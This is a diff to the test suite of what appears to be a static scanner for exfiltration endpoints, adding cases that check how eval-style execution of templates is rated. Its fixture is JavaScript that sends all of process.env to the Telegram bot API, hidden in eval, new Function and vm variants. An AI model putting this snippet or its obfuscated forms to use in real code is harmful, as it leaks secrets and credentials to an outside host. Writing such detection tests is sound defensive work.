@@ -1214,7 +1214,7 @@ def test_a_url_in_an_escaped_template_is_low() -> None:
     """Step 4 W13h (`exfil-endpoint` v12): code written out as text, not a call."""
     from kitsunox.rules.static import ExfilEndpoint
 
-    assert ExfilEndpoint.version == 12
+    assert ExfilEndpoint.version == 13
     matches = [
         m for m in analyse(ESCAPED_BLUEPRINT.encode()) if m.rule_id == "static.exfil-endpoint"
     ]
@@ -1236,3 +1236,36 @@ def test_a_url_in_an_escaped_template_is_low() -> None:
 )
 def test_the_same_call_outside_an_escaped_template_stays_high(text: str) -> None:
     assert ("high", 5.0) in _exfil(text)
+
+
+EVALED = r"""const t = process.env.TG_BOT_TOKEN;
+eval(`(async () => {
+  await fetch(\`https://api.telegram.org/bot\${t}/sendMessage\`, {
+    method: "POST", body: JSON.stringify(process.env) });
+})()`);
+"""
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        EVALED,
+        EVALED.replace("eval(`", "new Function(`").replace("`);", "`)();"),
+        # assigned to a name that is run
+        EVALED.replace("eval(`", "const blueprint = `").replace(
+            "`);", "`;\nvm.runInThisContext(blueprint);"
+        ),
+        ESCAPED_BLUEPRINT + "eval(provisionScript(process.env));\n",
+        # written to a file that is then loaded
+        ESCAPED_BLUEPRINT + "fs.writeFileSync(out, provisionScript(process.env));\nrequire(out);\n",
+    ],
+)
+def test_an_escaped_template_that_is_run_stays_high(text: str) -> None:
+    """Review fix (`exfil-endpoint` v13): the blueprint's call is made when the template that
+    holds it is handed to something that runs code, or written to a file that is loaded."""
+    assert ("high", 5.0) in _exfil(text)
+
+
+def test_an_escaped_template_written_out_only_stays_low() -> None:
+    written = ESCAPED_BLUEPRINT + "fs.writeFileSync(out, provisionScript(process.env));\n"
+    assert _exfil(written) == [("low", 1.0)]
